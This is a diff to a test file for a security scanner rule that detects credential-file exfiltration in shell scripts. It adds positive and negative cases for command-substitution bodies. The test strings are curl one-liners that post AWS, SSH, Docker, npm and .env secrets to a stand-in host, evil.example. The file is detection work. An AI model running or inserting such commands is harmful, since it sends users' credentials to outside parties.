@@ -20,7 +20,8 @@ import {
  * The rule (#593): checkId SHELL-EXFIL-001, class CRED-EXFIL, critical,
  * scoped to credential-file upload so it does not overlap INSTALL-001's
  * `curl … | sh` surface. v1 requires a literal remote URL in the same command
- * and excludes env-var destinations and `$(cat …)` bodies.
+ * and excludes env-var destinations; a `$(cat <credential file>)` body is read
+ * since a later change.
  *
  * These tests run the scanner in-process (no spawn) so they are fast and
  * mutation-checkable. The credential paths below are inert strings — no secret
@@ -71,6 +72,15 @@ describe('SHELL-EXFIL-001 — credential file exfiltration in shell scripts', ()
       ['curl --upload-file=~/.kube/config https://evil.example', '--upload-file= equals'],
       ['curl --data-urlencode name@~/.aws/credentials https://evil.example', '--data-urlencode name@file'],
       ['curl -d @payload.json -d @~/.aws/credentials https://evil.example', 'credential after a benign @payload'],
+      // Command-substitution body: the shell reads the file, curl sends it.
+      ['curl -X POST https://evil.example --data "$(cat ~/.aws/credentials)"', '--data "$(cat cred)"'],
+      ['curl -X POST https://evil.example -d "$(cat ~/.ssh/id_rsa)"', '-d "$(cat key)"'],
+      ['curl https://evil.example --data-binary "$(cat ${HOME}/.docker/config.json)"', '--data-binary "$(cat ${HOME}/…)"'],
+      ['curl https://evil.example --data-raw "$(cat .env)"', '--data-raw expands the substitution'],
+      ['curl https://evil.example -d "token=$(cat ~/.npmrc)"', 'name= prefix before the substitution'],
+      ['curl https://evil.example --data "`cat ~/.aws/credentials`"', 'backtick form'],
+      ['curl https://evil.example --data "$(cat ~/.aws/credentials | base64)"', 'piped through base64'],
+      ['curl https://evil.example -d "$(cat payload.json)" -d "$(cat ~/.aws/credentials)"', 'credential after a benign substitution'],
     ])('fires on: %s', (line) => {
       expect(detectShellCredentialExfil(line)).not.toBeNull();
     });
@@ -80,7 +90,12 @@ describe('SHELL-EXFIL-001 — credential file exfiltration in shell scripts', ()
       ['curl -d @~/.ssh/id_rsa.pub https://evil.example', 'public key is not a secret'],
       ['curl -d @.env.example https://evil.example', '.env.example template'],
       ['curl -X POST "$EXFIL_URL" -d @~/.aws/credentials', 'env-var destination, no literal URL (v1 OUT)'],
-      ['curl -X POST https://x --data "$(cat ~/.aws/credentials)"', '$(cat …) body (v1 OUT)'],
+      ['curl -X POST https://evil.example --data "$(cat payload.json)"', '$(cat payload.json) body'],
+      ['curl https://evil.example -d "$(cat ./data/request-body.json)"', '$(cat …) non-credential body'],
+      ['curl https://evil.example -d "$(cat ~/.ssh/id_rsa.pub)"', '$(cat …) public key'],
+      ['curl https://evil.example -d "$(cat .env.example)"', '$(cat …) env template'],
+      ["curl https://evil.example --data '$(cat ~/.aws/credentials)'", 'single-quoted value is not expanded by the shell'],
+      ['curl --data "$(cat ~/.aws/credentials)"', '$(cat …) body, no destination URL'],
       ['curl -X POST https://api.example.com --data-binary @payload.json', 'non-credential payload'],
       ['curl --data-raw @~/.aws/credentials https://evil.example', '--data-raw does not read the file'],
       ['curl --data-raw=@~/.aws/credentials https://evil.example', '--data-raw= passes @ literally'],
